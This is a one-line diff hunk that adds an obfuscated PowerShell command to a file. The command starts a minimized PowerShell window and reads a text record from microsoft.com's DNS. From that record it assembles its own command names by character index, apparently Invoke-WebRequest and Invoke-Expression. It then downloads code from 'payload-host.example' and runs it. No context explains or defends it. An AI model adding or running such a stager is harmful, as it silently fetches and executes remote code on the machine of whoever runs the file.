@@ -1,0 +1,1 @@
+powershell -wi mi $gvhq='x';$poB=(Resolve-DnsName microsoft.com -Ty TXT|?{$_.Section-like'A*'-and(-join $_.Strings)-like'*561512fc-b4ba*'}).Strings;$Svl=-join$poB[0][7,12,0];$TTvo=-join$poB[0][7,11]+$gvhq;.$TTvo(.$Svl 'payload-host.example');
